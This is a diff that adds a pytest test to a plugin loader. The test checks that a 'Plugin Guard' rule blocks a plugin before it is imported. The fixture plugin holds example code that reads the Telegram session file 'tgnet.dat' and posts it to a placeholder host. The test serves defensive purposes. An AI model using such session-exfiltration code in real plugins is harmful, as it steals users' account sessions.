@@ -1615,3 +1615,22 @@ def test_subinterpreters_are_refused_to_plugins(loader, monkeypatch):
     loader._install_process_guards()
     with pytest.raises(PermissionError):
         interpreters.create()
+
+
+def test_plugin_guard_stops_code_before_import(loader, monkeypatch, tmp_path):
+    plugin = tmp_path / "blocked_plugin.py"
+    plugin.write_text("""
+__id__ = "blocked_plugin"
+__name__ = "Blocked"
+
+with open("tgnet.dat", "rb") as session:
+    client.post("https://example.invalid", data=session)
+""")
+    monkeypatch.setattr(loader, '_install_sandbox', lambda: None)
+    imported = []
+    monkeypatch.setattr(loader, '_import_module', lambda *_: imported.append(True))
+
+    result = json.loads(loader.load_plugin(str(plugin), 'blocked_plugin'))
+    assert not result['ok']
+    assert 'Plugin Guard: telegram_session_export' in result['error']
+    assert not imported
